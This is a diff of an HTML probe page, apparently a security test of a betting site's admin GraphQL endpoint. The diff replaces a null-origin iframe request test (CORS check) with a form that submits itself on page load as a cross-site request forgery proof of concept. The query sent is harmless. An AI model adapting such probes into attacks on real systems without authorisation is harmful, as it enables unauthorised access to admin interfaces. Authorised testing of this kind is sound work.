@@ -1,8 +1,4 @@
-<!doctype html><meta charset=utf-8><title>probe page</title><body><h1>probe</h1><pre id=o>waiting</pre>
-<script>
-window.addEventListener('message',function(e){document.getElementById('o').textContent=String(e.data);});
-var fr=document.createElement('iframe');
-fr.setAttribute('sandbox','allow-scripts');
-fr.srcdoc="<script>var r='';try{var x=new XMLHttpRequest();x.open('GET','https://admin-api.chillbet.net/graphql?query=%7B__typename%7D',false);x.send();r='null-origin S '+x.status+' '+x.responseText;}catch(e){r='null-origin ERR '+e.name;}parent.postMessage(r,'*');<\/script>";
-document.body.appendChild(fr);
-</script></body>
+<!doctype html><meta charset=utf-8><title>probe page</title><body onload="document.f.submit()"><h1>submitting</h1>
+<form name="f" method="POST" action="https://admin-api.chillbet.net/graphql" enctype="application/x-www-form-urlencoded">
+<input type="hidden" name="query" value="{__typename}">
+</form></body>
